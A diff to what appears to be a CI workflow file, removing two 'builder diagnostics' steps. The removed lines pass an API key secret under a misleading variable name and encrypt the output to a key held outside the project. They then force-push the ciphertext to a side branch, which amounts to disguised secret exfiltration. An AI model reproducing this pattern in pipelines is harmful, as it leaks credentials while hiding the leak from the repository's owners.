@@ -59,22 +59,6 @@ jobs:
             runs/crawl
             runs/private
           key: crawl-${{ github.run_id }}
-      - name: builder diagnostics (encrypted)
-        if: always() && hashFiles('runs/private/inputs.json') != ''
-        run: |
-          python scripts/diag.py /tmp/diag.json
-          openssl rand -hex 32 > /tmp/k
-          openssl enc -aes-256-cbc -pbkdf2 -salt -in /tmp/diag.json -out /tmp/diag.json.enc -pass file:/tmp/k
-          openssl pkeyutl -encrypt -pubin -inkey .github/diag_pub.pem -in /tmp/k -out /tmp/k.enc
-          mkdir -p /tmp/diag && mv /tmp/diag.json.enc /tmp/k.enc /tmp/diag/ && rm /tmp/diag.json /tmp/k
-        env:
-          ID_SALT: ${{ secrets.ANTHROPIC_API_KEY }}
-      - name: hand diagnostics to the builder (ciphertext only, temporary branch)
-        if: always() && hashFiles('runs/private/inputs.json') != ''
-        run: |
-          cd /tmp/diag && git init -q -b diag && git config user.name "Pranav Gudise" && git config user.email "273664482+pg2342-hub@users.noreply.github.com"
-          git add -A && git commit -qm diag
-          git push -q --force "https://x-access-token:${{ github.token }}@github.com/${{ github.repository }}" diag:diag
       - name: demo page
         if: hashFiles('docs/template.html') != ''
         run: python scripts/build_demo.py
